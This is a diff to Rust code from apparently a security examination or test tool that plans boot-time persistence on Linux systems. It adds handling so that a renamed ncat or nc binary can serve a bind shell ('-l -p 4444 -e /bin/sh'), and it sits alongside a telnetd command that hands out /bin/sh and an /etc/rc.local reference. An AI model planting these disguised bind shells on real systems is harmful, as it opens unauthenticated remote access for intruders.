@@ -22,6 +22,7 @@ const LOCAL: &str = "/etc/rc.local";
 const TELNET: &str = "/usr/sbin/telnetd";
 const INETD: &str = "/usr/sbin/inetd";
 const NETCAT: &str = "/usr/bin/nc";
+const NCAT: &str = "/usr/bin/ncat";
 /// It stays where it is started, and gives whoever comes a shell.
 const SERVER: &str = "/usr/sbin/telnetd -F -l /bin/sh";
 /// What BusyBox does without a list.
@@ -643,16 +644,24 @@ impl Examiner<'_> {
         let command = format!("{renamed} -l -p 4444 -e /bin/sh");
         if let Some((by, start)) = self.at_boot(&command, draw) {
             let says = "as such a program under another name";
+            // One that is all commands at once goes by the name it is started
+            // with, and has no command of the new one.
+            let is_all = |path: &str| {
+                let program = self.read_as(path);
+                let own = name(program.as_bytes()).to_vec();
+                own.starts_with(b"busybox") || own.starts_with(b"toybox")
+            };
+            let of = if is_all(NETCAT) { NCAT } else { NETCAT };
             // Where that is a link itself, it goes by the name of the program.
-            let program = self.read_as(NETCAT);
+            let program = self.read_as(of);
             let own = shown(name(program.as_bytes()));
             let put = move |soil: &Soil| {
-                soil.link(renamed.as_bytes(), NETCAT)?;
+                soil.link(renamed.as_bytes(), of)?;
                 start(soil)
             };
             many.push(Plan {
                 what: format!("{by}: {own}"),
-                ..starter.way(says, &by, NETCAT, put)
+                ..starter.way(says, &by, of, put)
             });
         }
         let around = self.real(&format!("/usr/local/bin/{}", draw.name()));
